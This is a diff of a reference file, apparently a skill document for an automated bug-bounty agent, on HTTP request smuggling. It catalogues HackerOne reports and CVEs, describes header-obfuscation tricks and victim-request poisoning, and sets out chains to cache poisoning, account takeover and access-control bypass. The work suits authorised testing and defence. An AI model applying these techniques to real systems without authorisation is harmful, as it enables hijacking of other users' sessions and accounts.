+- **#740037** — LINE: TE.CL on admin load balancer → admin account takeover — High.
+- **#648434** — IBB: multi-vendor smuggling corpus (Jetty/Pound/Apache/etc.), WAF-blind unlogged requests — **Critical 9.8**.
+- **#526880 / #1120982** — U.S. DoD: request smuggling — resolved.
+- **#726773** — GSA: smuggling on `labs.data.gov` — resolved.
 
-### Parser-layer (Node llhttp / WEBrick)
-- **H1 #713285** — Periscope (pscp.tv / periscope.tv) — 3-tier detection: (1) **time-delay oracle** — chunked encode with a large hex size → 504 with 30s/60s delay proves smuggling (DoS); (2) "two requests / two responses" low-impact proof (add two CRLFs at end of 2nd GET; use exact CL for POST); (3) **victim-request poisoning** — inject a GET into the victim's request, `content-length` larger than the body, no trailing CRLFs so the poisoned prefix lands next — high-traffic prod (www.pscp.tv) can only be proven by editing a victim's own request (account-description edit at scale). Impact: DoS, CSRF-token bypass + cookie injection → link attacker account with **google/twitter victim account** (see #704489).
-- **H1 #715996** — Twitter — same vuln class re-reported on twitter.com (cf. #713285): detection = valid chunked accepted by backend, then large hex chunk size → response delay; exploit = the TWEET request as the smuggled 2nd request — a successful desync **tweets from the victim's account** (state-changing confirmation).
-- **H1 #1501679** — Node llhttp — multi-line (obs-fold) `TE` (`chunked` + newline, `identity`)
-  — Node reads chunked, proxy reads identity (CVE-2022-32215); **#1665156** incomplete fix (Node 16.16/18.7 still affected).
-- **H1 #1630667** — duplicate re-post of #1501679 (Node/Noble misparse family; cache-poison + credential-theft impact, no new technique).
-- **H1 #1524555** — Node `Transfer-Encoding: chunkedchunked` — substring match
-  (CVE-2022-32214).
-- **H1 #1630668** — duplicate re-post of #1524555 (same chunkedchunked substring family).
-- **H1 #1524692** — Node LF-only header delimiters (CVE-2022-32213).
-- **H1 #1630669** — duplicate re-post of #1524692 (LF delimiter family).
-- **H1 #1238099** — Node llhttp chunk-extension `\n` vs ATS — end-of-chunk confusion.
-- **H1 #1238709** — Node `Content-Length : 5` space-before-colon.
-- **H1 #2001873 / #2032842** — CR-only header delimiter `X-Abc:\rxTransfer-Encoding`.
-- **H1 #1675191** — header not CRLF-terminated, empty value `x:\nTransfer-Encoding: chunked`.
-- **H1 #2237099** — Node leading-space before Content-Length.
-- **H1 #922597** — Node CR→hyphen `Content[CR]Length` → `Content-Length`.
-- **H1 #965267** — WEBrick `/chunked/io` regex substring `AAAchunkedBBB`.
+**Vendor IBB reports (11):**
+- **#758445** — Squid 3.x/4.x smuggling + security-filter bypass — **Critical 9.6**.
+- **#1594627** — Apache mod_proxy_ajp request smuggling — resolved.
+- **#1630667 / #1630668 / #1630669** — Node.js llhttp CVE-2022-32215/32213/32214 — resolved.
+- **#1667974** — Apache pause-based desync — resolved.
+- **#1888760 / #2280391** — header-parsing request smuggling — resolved.
+- **#2299692** — Apache Tomcat CVE-2023-45648 trailer parsing — resolved.
+- **#2327341** — Apache Tomcat CVE-2024-21733 client-side desync — resolved.
+- **#1391549** — Request line injection via HTTP/2 in Apache mod_proxy — resolved.
+- **#2032842** — Empty headers separated by CR (IBB) — resolved.
 
-### Apache Tomcat / Tomcat-focused
-- **H1 #2299692** — Tomcat trailer-section no-colon parse bug (prior to 11.0.0-M11 / 10.1.13 / 9.0.80 / 8.5.93) — a trailer line without a colon (`Content: hello` style) causes Tomcat to skip following lines until the last valid colon-separated key-value pair → the 2nd request's headers get eaten as trailer and only its body is processed as the next request (nginx/other parsers treat lines 12–21 as a 2nd request → multi-implementation desync).
-- **H1 #2280391** — Tomcat 9 — an oversized trailer header (`testtrailer: aaa…` 8179×a, total > header-size limit, IOException) makes Tomcat treat a single request as multiple requests → request smuggling when behind a reverse proxy.
-- **H1 #2327341** — Tomcat **client-side de-sync (CSD)** (CVE-2023-46589) — server fails to correctly process the `Content-Length` of POST requests; attacker forces the victim's *browser* to desync its connection, smuggling sensitive data from server/client connections.
-- **H1 #1594627** — Apache mod_proxy_ajp (CVE-2022-26317) — info disclosure / possible RCE via planted request.
-- **H1 #3484431** — curl `curl_add_custom_headers` lacks CRLF validation → header injection → HRS + SSRF.
-- **H1 #3249936** — curl ignores the CL+TE conflict — toolchain advisory.
+**Node.js program reports (10):**
+- **#735748** — malformed Transfer-Encoding; **#922597** — CR-to-Hyphen conversion; **#1238099** — ignoring chunk extensions; **#1238709** — accepting space before colon; **#1501679** — multi-line TE; **#1524692** — improper delimiting; **#1665156** — improper fix for CVE-2022-32215; **#2237099** — Content-Length obfuscation; **#3723248** — `Connection: close<TAB>` in llhttp — all resolved.
 
-### Non-findings / informational
-- **#735748** — PDF attachment only, no readable body — cited as a coverage gap.
-- **#643225** — host-header 421 ❌ (non-finding, out of class).
+**Cloudflare rule-engine reports (2):**
+- **#1478633** — smuggling in Transform Rules via hex escape sequences — resolved.
+- **#1575912** — smuggling with Origin Rules using newlines in `host_header` — resolved.
+
+**Other (3):** **#777651 / #1631228** — Stripo `my.stripo.email`/`demo.stripo.email` smuggling — resolved; **#1063493** — Acronis `promosandbox.acronis.com` mass redirect — Low; **#1063627** — Acronis `consumer.acronis.com` — resolved.
+
+**CVEs (18 direct, NVD-verified):**
+- **CVE-2023-25690** — Apache mod_proxy CRLF/header-injection smuggling — 9.8 (CISA KEV).
+- **CVE-2024-38476** — Apache request smuggling/SSRF/local script exec via malicious backend response headers — 9.8.
+- **CVE-2022-22536** — SAP NetWeaver/Content Server/Web Dispatcher smuggling + concatenation, unauth victim-request prepend → full compromise — **10.0**.
+- **CVE-2022-22720** — Apache fails to close inbound connection when discarding body → smuggling — 7.5.
+- **CVE-2021-40346** — HAProxy `htx_add_header` integer overflow → smuggling + http-request ACL bypass — 5.0.
+- **CVE-2022-32213 / 32214 / 32215** — Node.js llhttp TE parsing / non-CRLF delimiting / multi-line TE — 6.5 each.
+- **CVE-2023-45648** — Tomcat trailer-header parsing smuggling — 5.3.
+- **CVE-2024-21733** — Tomcat HTTP/2 connector client-side desync — 5.3.
+- **CVE-2022-26377** — Apache mod_proxy_ajp obs-fold smuggling — 5.0.
+- **CVE-2021-36740** — Varnish HTTP/2 smuggling + VCL authz bypass — 6.4.
+- **CVE-2021-33193** — Apache HTTP/2 method validation bypass → request splitting/cache poisoning — 5.0.
+- **CVE-2019-18676** — Squid smuggling → heap overflow/DoS/cache poisoning — 5.0.
+- **CVE-2018-11759** — mod_jk path-normalization smuggling/security-check bypass — 5.0.
+- **CVE-2018-1305** — Tomcat security-constraint bypass on reused connections — 4.0.
+- **CVE-2020-1938** — Tomcat AJP Ghostcat — 7.5 (adjacent AJP-desync class).
+- **CVE-2020-28483** — Gin trusts `X-Forwarded-For` from any client → IP spoofing/authz bypass — 7.1.
+- **Cluster (14, via #648434/#758445):** CVE-2017-7656/7657/7658 (Jetty HTTP/0.9 + TE + tolerant parsing), CVE-2016-8743 (Apache whitespace/parsing), CVE-2018-8004 (ATS), CVE-2016-10711 (Pound), CVE-2016-2086 (Node.js), CVE-2016-6816 (Tomcat HTTP/0.9), CVE-2015-5739/5740 (Go net/http), CVE-2015-3183 (Apache chunk-header truncation), CVE-2019-18678/2020-15811/2020-8449 (Squid).
+- **Adjacent:** CVE-2023-44487 (HTTP/2 rapid reset, 7.5, exploited in the wild) — HTTP/2 hardening note.
+
+**Excluded (unverifiable — do not cite):**
+- **H1 IDs #1542106, #1609957, #1798662, #705073, #970714** — returned 404 on the H1 API (private/non-existent).
+- **CVE-2022-28614/28615, CVE-2022-22719, CVE-2021-26690, CVE-2019-0217, CVE-2024-27283, CVE-2023-25691, CVE-2025-31693, CVE-2024-39683/39884, CVE-2022-3435, CVE-2020-14047, CVE-2016-1000102** — NVD descriptions reference different bug classes (buffer overreads, DoS, Veritas, Airflow, Drupal, ZITADEL, kernel, rejected IDs), NOT smuggling.
+- Any bounty amount; any "H2.CL/H2.TE" H1 report without a verifiable public title.
 
 ---
 
 ## Validation Subagent
 
-Before logging a finding, spawn a dedicated subagent to independently confirm
-exploitability:
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
 
-1. Pass the exact raw request/response bytes, the dialect family used, and the
-   OOB evidence to the subagent.
-2. The subagent must **reproduce the de-sync against the same endpoint** using
-   its own socket + own collab marker — not restate our hypothesis.
-3. If victim-impact type proof is impossible without touching strangers, the
-   corroborating "collaborator echo-in-a-legit-request" must be demonstrated.
-4. Only after that independent confirmation, capture evidence, assess severity,
-   and log it.
+1. Pass all evidence (raw CRLF request, variant, target, tooling output) to the subagent.
+2. The subagent must independently **replay the payload on a fresh connection** and reproduce the ~30s/504 time-delay ×3, then capture an impact proof (Collaborator header hit, poisoned-cache before/after on a second clean client, or an internal-path response) — not restate the hypothesis.
+3. For poisoned-socket/cookie-theft proof, the subagent must use its own test traffic only (low-traffic path, private Collaborator/Pipedream instance).
+4. Only after validation, capture evidence, assign severity, and log the finding.
 
-This gate prevents the class's #1 failure mode — false-positives from
-"self-sync parser disagreement" — from ever landing in the report.
+This gate prevents single-200 false positives — smuggling is probabilistic and the report must stand on a reproducible delay + impact proof.
 
 ## Related Skills & Chains
 
-- **`hunt-cache-poison`** — Smuggling + cache is the canonical critical chain (#919175
-  Basecamp; #726773 Data.gov). Chain primitive: one smuggled request whose response
-  `301`/HTML is cached under a popular URL → all visitors served attacker content
-  for the cache TTL.
-- **`hunt-auth-bypass`** — Smuggling reaches internal-only places the front ACL
-  blocks (HAProxy `/flag`, ATS `/admin`, Tomcat). Chain primitive: smuggled
-  `GET /admin/users` past the ACL → backend processes the internally-routed request.
-- **`hunt-idor`** — The smuggled header attaches the NEXT user's session cookies to
-  an attacker-requested path (`api.zomato.com`/`userdetails`). Chain primitive:
-  `GET /api/me` with no cookies → coerced next socket; response PII/header via IDOR.
-- **`hunt-xss`** — Desync into a response stream = a reflected/stored XSS without a
-  parameter into the next victim's page (`labs.data.gov`); XSS-class trigger.
-- **`security-arsenal`** — reach for the smuggling payload bank (CL.TE/TE.CL/TE.TE
-  obfuscations, H2.CL downgrade probes, h2csmuggler one-liners, Burp Request
-  Smuggler config) and the `$collab` verify echo.
-- **`triage-validation`** — Run the Pre-Severity Gate: the de-sync must land on a
-  different client/session than your own follow-up (self-delta = parser signal only).
+- **`hunt-cache-poison`** — desync → `X-Forwarded-Host`/`s-maxage` cache poisoning is the primary chain (Basecamp #919175 pattern).
+- **`hunt-ssrf` / `hunt-ssrf-cloud`** — IBB #648434's "unlogged requests for SSRF" enabler chains straight into internal/metadata access.
+- **`hunt-ato`** — session-cookie/token theft via absolute-URI smuggling (Slack #737140, Zomato #771666) is an ATO chain primitive.
+- **`hunt-host-header`** — `X-Forwarded-Host` trust overlaps with host-header poisoning methodology.
+- **`hunt-xss`** — persistent cache-poisoned JS (Basecamp #919175) delivers stored XSS to every visitor.
+- **`hunt-http-param-pollution` / `hunt-crlf`** — CRLF/whitespace/header-obfuscation overlaps with header-injection methodology.
+- **`security-arsenal`** — Burp HTTP Request Smuggler, `defparam/smuggler.py`, `assetnote/h2csmuggler`, `regilero/HTTPWookiee`, Turbo Intruder (single-socket replay), Burp Collaborator/Pipedream.
+- **`wstg`** — WSTG-INPV-07 (HTTP methods/XST-adjacent), WSTG-INPV-15 (HTTP request smuggling, dedicated), WSTG-CONF-01 (HTTP methods); use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
